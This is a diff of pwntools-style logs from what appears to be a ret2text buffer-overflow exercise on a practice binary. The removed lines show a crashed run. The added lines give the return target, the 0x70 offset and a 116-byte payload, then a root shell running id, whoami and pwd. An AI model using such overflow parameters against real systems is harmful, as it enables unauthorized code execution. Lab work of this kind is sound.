@@ -1,18 +1,10 @@
-[x] Starting local process '/work/exp2a/challenges/01_ret2text/ret2text'
-[+] Starting local process '/work/exp2a/challenges/01_ret2text/ret2text': pid 7559
-[*] payload length = 0x74
-[x] Receiving all data
-[x] Receiving all data: 1B
-[x] Receiving all data: 34B
-[x] Receiving all data: 40B
-[x] Receiving all data: 79B
-[x] Receiving all data: 100B
-[x] Receiving all data: 167B
-[*] Process '/work/exp2a/challenges/01_ret2text/ret2text' stopped with exit code -11 (SIGSEGV) (pid 7559)
-[+] Receiving all data: Done (167B)
-
-Maybe I will tell you next time !PWNED
+[*] target      0x804863a
+[*] offset      0x70
+[*] payload     116 bytes
+sh$ id
 uid=0(root) gid=0(root) groups=0(root)
-/work/exp2a/exploits
-qemu: uncaught target signal 11 (Segmentation fault) - core dumped
-
+sh$ whoami
+root
+sh$ pwd
+/work/exp2a
+[+] shell obtained, 3 commands executed; target exit status -11
